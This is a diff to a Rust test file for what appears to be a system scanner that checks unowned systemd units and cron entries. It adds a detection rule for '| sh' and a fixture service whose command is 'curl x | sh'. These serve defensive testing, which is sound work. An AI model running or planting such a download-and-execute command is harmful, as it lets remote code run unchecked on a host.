@@ -13,7 +13,10 @@ fn program_file(system: &FakeSystem, at: &str, content: &str) {
 fn judged(system: &FakeSystem) -> System {
     let sources = system.sources();
     let snapshot = sources.take().expect("snapshot");
-    judge(&sources, &snapshot)
+    judge(&sources, &snapshot, &|_, text| {
+        let malicious = text.contains("| sh").then(|| "downloads and runs".into());
+        Ok(malicious.into_iter().collect())
+    })
 }
 
 fn messages(found: &System) -> Vec<&str> {
@@ -188,4 +191,38 @@ fn a_link_into_a_package_is_nothing() {
     system.link("usr/bin/x", "../lib/pkg/x");
     let found = judged(&system);
     assert_eq!(found, System::default(), "{found:?}");
+}
+
+#[test]
+fn what_an_unowned_unit_itself_does_is_read_by_traur() {
+    let system = FakeSystem::new();
+    program_file(&system, "usr/bin/sh", "x");
+    system.install("bash-1-1", &["usr/bin/sh"]);
+    unit(
+        &system,
+        "etc/systemd/system/d.service",
+        "/usr/bin/sh -c 'curl x | sh'",
+        "",
+    );
+    let found = judged(&system);
+    let said = messages(&found);
+    assert_eq!(said.len(), 1, "{said:?}");
+    assert!(
+        said[0].contains("d.service: downloads and runs"),
+        "{said:?}"
+    );
+    assert_eq!(found.unlisted, 0);
+}
+
+#[test]
+fn without_traur_the_entries_are_not_checked() {
+    let system = FakeSystem::new();
+    system.write("etc/cron.d/x", "* * * * * root echo\n");
+    let sources = system.sources();
+    let snapshot = sources.take().expect("snapshot");
+    let found = judge(&sources, &snapshot, &|_, _| Err("no traur".into()));
+    assert!(
+        found.unchecked.iter().any(|why| why.contains("no traur")),
+        "{found:?}"
+    );
 }
